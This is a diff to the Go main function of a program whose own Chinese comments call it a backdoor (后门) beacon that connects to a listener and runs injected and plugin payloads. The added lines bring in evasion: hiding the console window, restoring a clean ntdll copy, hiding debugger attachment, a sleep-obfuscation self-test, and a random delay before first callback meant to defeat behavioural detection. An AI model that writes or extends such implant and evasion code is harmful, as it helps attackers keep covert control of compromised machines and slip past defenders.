@@ -42,6 +42,14 @@ const (
 )
 
 func main() {
+	// 无黑窗：默认构建是 GUI 子系统（-H=windowsgui），这里为空转；只有控制台
+	// 调试版才会命中并脱离控制台。放在最早期，避免窗口闪一下。
+	hideConsoleWindow()
+
+	// 进程级隐蔽初始化尽量早做：恢复 ntdll 干净副本、隐藏调试器附加、安静化
+	// 控制台。失败只降级（见 stealthStart），不影响后门功能。
+	stealthStart()
+
 	// 子进程模式（PE 插件隔离执行）必须在装载配置之前分流：子进程只做事，
 	// 不连监听器、不读密钥文件。
 	childKind := flag.String("run-plugin", "", "内部使用：以子进程方式执行插件（pe）")
@@ -53,6 +61,7 @@ func main() {
 	sleep := flag.Int("sleep", 0, "覆盖心跳间隔（秒）")
 	initOnly := flag.Bool("init", false, "只生成/补齐配置文件后退出")
 	once := flag.Bool("once", false, "领一条任务执行完就退出（自测用）")
+	maskTest := flag.Bool("mask-test", false, "内部测试：反复执行睡眠混淆并打印自检标记")
 	// 注入/克隆载荷（编译期已注入配置）会被反射加载进宿主进程内执行：此时
 	// 进程的命令行属于宿主（例如 cmd.exe /c ping ...），绝不能把它交给
 	// flag.Parse——遇到未知参数时 flag 包会直接 os.Exit(2)，把宿主进程带走。
@@ -61,6 +70,10 @@ func main() {
 		flag.Parse()
 		if *childKind != "" {
 			runPluginChild(*childKind, *childEntry)
+			return
+		}
+		if *maskTest {
+			runSleepMaskSelfTest()
 			return
 		}
 	}
@@ -86,6 +99,8 @@ func main() {
 
 	log.Printf("后门启动：beacon_id=%s，主机=%s，监听器=%s，sleep=%ds",
 		b.host.BeaconID, b.host.Hostname, cfg.ListenerAddr, b.sleepSeconds())
+	// 首次回连前随机等待：打散「进程刚启动就外联」的行为特征。
+	startupDelay(cfg.StartupDelaySeconds)
 	if err := b.runLoop(ctx, *once); err != nil {
 		log.Printf("退出：%v", err)
 	}
